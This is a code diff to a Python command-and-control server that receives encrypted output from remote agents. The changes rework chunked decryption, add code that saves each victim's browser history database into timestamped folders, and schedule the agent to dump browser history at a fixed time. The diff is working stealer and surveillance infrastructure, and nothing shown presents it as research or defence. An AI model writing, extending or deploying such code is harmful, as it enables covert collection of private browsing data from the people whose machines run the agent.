@@ -103,15 +103,45 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                 id = output.split(":")[2]
                 print("Size: " + size)
                 print("ID: " + id)
-                total_received = 0
-                full_output = b""
-                while total_received < int(size):
+                total_decrypted = 0
+                decrypted_output = b""
+                buffer = b""
+                
+                # Process chunks until we've received all the data
+                while total_decrypted < int(size):
+                    # Receive more data
                     data = conn.recv(4096)
                     if not data:
                         break
-                    full_output += data
-                    total_received += len(data)
-                output = decrypt(ConvertToReadableMessage(full_output.decode()).encode(), symmetricKey).decode('utf-8')
+                    buffer += data
+                    
+                    # Process all complete chunks in the buffer
+                    while b"<-Brother|" in buffer:
+                        # Find the end of the current chunk
+                        end_marker = b"<-Brother|"
+                        end_pos = buffer.find(end_marker) + len(end_marker)
+                        
+                        # Extract one complete chunk
+                        chunk = buffer[:end_pos]
+                        buffer = buffer[end_pos:]  # Keep remaining data for next iteration
+                        
+                        # Decrypt this chunk
+                        try:
+                            chunk_str = chunk.decode()
+                            if CheckIfMessageIsValid(chunk_str):
+                                readable_chunk = ConvertToReadableMessage(chunk_str)
+                                decrypted_chunk = decrypt(readable_chunk.encode(), symmetricKey)
+                                decrypted_output += decrypted_chunk
+                                total_decrypted += len(decrypted_chunk)
+                        except Exception as e:
+                            print(f"Error decrypting chunk: {e}")
+                            break
+                        
+                        # Check if we're done
+                        if total_decrypted >= int(size):
+                            break
+                
+                output = decrypted_output.decode('utf-8')
                 print(output)
 
                 # debug
@@ -134,15 +164,45 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                         if MsgType == "Command":
                             print("Size: " + size)
                             print("ID: " + id)
-                            total_received = 0
-                            full_output = b""
-                            while total_received < int(size):
-                                data = conn.recv(4096)
+                            total_decrypted = 0
+                            decrypted_output = b""
+                            buffer = b""
+                            
+                            # Process chunks until we've received all the data
+                            while total_decrypted < int(size):
+                                # Receive more data
+                                data = conn.recv(10240)
                                 if not data:
+                                    break
+                                buffer += data
+                                
+                                # Process all complete chunks in the buffer
+                                while b"<-Brother|" in buffer:
+                                    # Find the end of the current chunk
+                                    end_marker = b"<-Brother|"
+                                    end_pos = buffer.find(end_marker) + len(end_marker)
+                                    
+                                    # Extract one complete chunk
+                                    chunk = buffer[:end_pos]
+                                    buffer = buffer[end_pos:]  # Keep remaining data for next iteration
+                                    
+                                    # Decrypt this chunk
+                                    try:
+                                        chunk_str = chunk.decode()
+                                        if CheckIfMessageIsValid(chunk_str):
+                                            readable_chunk = ConvertToReadableMessage(chunk_str)
+                                            decrypted_chunk = decrypt(readable_chunk.encode(), symmetricKey)
+                                            decrypted_output += decrypted_chunk
+                                            total_decrypted += len(decrypted_chunk)
+                                    except Exception as e:
+                                        print(f"Error decrypting chunk: {e}")
                                         break
-                                full_output += data
-                                total_received += len(data)
-                            output = decrypt(ConvertToReadableMessage(full_output.decode()).encode(), symmetricKey)
+                                    
+                                    # Check if we're done
+                                    if total_decrypted >= int(size):
+                                        break
+                            
+                            output = decrypted_output
                         print(output.decode('utf-8'))
                         if(int(size) == len(output)):
                             conn.send(ConvertToClientReadableMessage(encrypt(b"VALID<|:|>" + id.encode(), symmetricKey)).decode().encode('utf-8'))
@@ -154,15 +214,47 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
             elif MsgType == "ProtoBuf":
                 Protobuftype = output.split(":")[2]
                 print("Size: " + size)
-                total_received = 0
-                full_output = b""
-                while total_received < int(size):
+                total_decrypted = 0
+                decrypted_output = b""
+                buffer = b""
+                
+                # Process chunks until we've received all the data
+                while total_decrypted < int(size):
+                    # Receive more data
                     data = conn.recv(4096)
                     if not data:
                         break
-                    full_output += data
-                    total_received += len(data)
-                outputb = decrypt(ConvertToReadableMessage(full_output.decode()).encode(), symmetricKey)
+                    buffer += data
+                    
+                    # Process all complete chunks in the buffer
+                    while b"<-Brother|" in buffer:
+                        # Find the end of the current chunk
+                        end_marker = b"<-Brother|"
+                        end_pos = buffer.find(end_marker) + len(end_marker)
+                        
+                        # Extract one complete chunk
+                        chunk = buffer[:end_pos]
+                        buffer = buffer[end_pos:]  # Keep remaining data for next iteration
+                        
+                        # Decrypt this chunk
+                        try:
+                            chunk_str = chunk.decode()
+                            if CheckIfMessageIsValid(chunk_str):
+                                readable_chunk = ConvertToReadableMessage(chunk_str)
+                                decrypted_chunk = decrypt(readable_chunk.encode(), symmetricKey)
+                                decrypted_output += decrypted_chunk
+                                total_decrypted += len(decrypted_chunk)
+                                print(f"Decrypted chunk: {len(decrypted_chunk)} bytes, total: {total_decrypted}/{size}")
+                        except Exception as e:
+                            print(f"Error decrypting chunk: {e}")
+                            break
+                        
+                        # Check if we're done
+                        if total_decrypted >= int(size):
+                            break
+                    
+                outputb = decrypted_output
+                print(f"Final decrypted size: {len(outputb)} bytes")
                 if Protobuftype == "SimpleStringOutput":
                     outputt = Serialize_pb2.SimpleStringOutput()
                     outputt.ParseFromString(outputb)
@@ -174,6 +266,16 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                     outputt.ParseFromString(outputb)
                     print("Browser Name: " + outputt.BrowserName)
                     print("User Profile: " + outputt.UserProfile)
+                    try:
+                        os.mkdir(os.path.join(current_dir, outputt.BrowserName))
+                        os.mkdir(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile))
+                        os.mkdir(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "History Dumps"))
+                    except FileExistsError:
+                        pass
+                    timee = str(time.time())
+                    os.mkdir(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "History Dumps", timee))
+                    with open(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "History Dumps", timee, "HistoryDump.sqlite"), "wb") as history_file:
+                        history_file.write(outputt.HistoryFile)
                     print("History File Size: " + str(len(outputt.HistoryFile)))
 
 def CommandTheAgent(conn, symmetricKey):
@@ -281,7 +383,7 @@ def main(oldKey):
                                         conn.send(ConvertToClientReadableMessage(encrypt(b'yes', symmetricKey)).decode().encode('utf-8'))
                                         link = base62.encodebytes(b'http://example.com/rules.xml')
                                         # + b'"' + link.encode('utf-8') + b'"'
-                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Clock.Minute == 11 && Clock.Hour == 17]{Test.Print(The best); <every>[5]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Clock.Minute == 55 && Clock.Hour == 15]{Browser.HistoryDump(); <every>[5]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                     CommandTheAgent(conn, symmetricKey)
                                 elif msg1 == oldKey:
                                     print("Old key matched")
